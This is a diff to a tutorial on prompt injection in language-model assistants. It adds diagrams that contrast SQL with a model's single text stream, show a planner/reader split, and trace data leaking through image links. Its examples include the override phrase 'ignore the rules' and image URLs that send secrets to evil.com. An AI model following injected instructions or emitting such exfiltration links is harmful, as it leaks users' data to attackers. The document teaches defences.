@@ -48,6 +48,14 @@ With SQL injection, there's a complete cure: the command and the data travel sep
 
 "Not always" is a different kind of statement here than otherwise. With a model that resists in 99% of cases, the attacker simply tries it a few hundred times. That's why you should calculate with it like this: *When the model is fooled, and it will be, what then?*
 
+```text
+SQL              command   |  value                two separate ways, the value never becomes a command
+
+language model   [ rules + document + question ]   one single text
+                             ^
+                             "ignore the rules" looks exactly like an instruction
+```
+
 ## 3. The dangerous trio
 
 An assistant becomes dangerous when three things come together:
@@ -193,6 +201,14 @@ None
 
 Even if the reader is deceived, only a category, a date and a number can come out. There's no room for an instruction. In the worst case, the amount is wrong, so it's checked. This is the same [Structured output](../../06_llm_engineering/topic_02_prompts_and_context/06_structured_output.md) as always, now as a protective wall.
 
+```mermaid
+flowchart LR
+    U["user's task"] --> P["model 1: plans<br/>has tools,<br/>never sees foreign text"]
+    F["foreign mail"] --> R["model 2: reads<br/>has no tools"]
+    R -->|"only checked values:<br/>date, amount"| P
+    P --> T["tools"]
+```
+
 ## 5. The secret way out: links and images
 
 An attack that has succeeded in several well-known products: the hidden text asks the model to put a picture in its answer.
@@ -222,6 +238,12 @@ print(clean_answer("Done. ![logo](https://evil.com/p.png?d=70000) See [policy](h
 ```
 
 As a second layer, a **Content Security Policy** in the browser, which only allows images from your own addresses. It also catches what the regular expression misses, for example images in HTML or in other spellings.
+
+```mermaid
+flowchart LR
+    A["hidden text in a document"] --> B["model writes an image link:<br/>evil.com/x.png?d=SECRET"] --> C["the interface loads the image<br/>by itself"] --> D["evil.com has the secret,<br/>nobody clicked"]
+    C -.->|"stop it here: only images<br/>from your own addresses"| E["nothing happens"]
+```
 
 ## 6. The system prompt isn't a secret
 
